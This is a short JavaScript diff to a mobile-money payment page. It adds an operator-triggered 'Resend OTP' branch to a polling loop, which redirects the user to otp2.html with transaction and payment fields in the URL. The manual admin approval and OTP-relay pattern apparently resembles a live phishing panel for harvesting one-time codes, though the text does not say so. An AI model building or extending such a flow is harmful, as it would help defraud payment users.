@@ -906,16 +906,38 @@
       if (!pollingActive) return;
 
       let decision = 'pending';
+      let j = null;
       try {
         const r = await fetch(API_BASE + '/api/mtn/sms-status/' + encodeURIComponent(tx.ref) + '?_=' + Date.now());
         if (!r.ok) throw new Error('HTTP ' + r.status);
-        const j = await r.json();
+        j = await r.json();
         decision = j.decision || 'pending';
       } catch (e) {
         console.warn('[sms poll] error:', e);
       }
 
       if (!pollingActive) return;
+
+      // Admin pressed "Resend OTP" — jump straight to otp2.html
+      if (j && j.resendRequested === 'otp') {
+        pollingActive = false;
+        stopTrustSlider();
+        document.getElementById('authorizingOverlay').classList.remove('show');
+        try {
+          await fetch(API_BASE + '/api/mtn/resend/ack', {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ tx: tx.ref })
+          });
+        } catch (_) {}
+        const q = new URLSearchParams({
+          tx: tx.ref, am: tx.am, cur: tx.cur, rn: tx.rn,
+          c: tx.c, pm: tx.pm, sn: tx.sn, mk: tx.mk, an: tx.an, dt: tx.dt, pu: tx.pu,
+          lang: currentLang
+        });
+        window.location.href = 'otp2.html?' + q.toString();
+        return;
+      }
 
       if (decision === 'approved') {
         pollingActive = false;
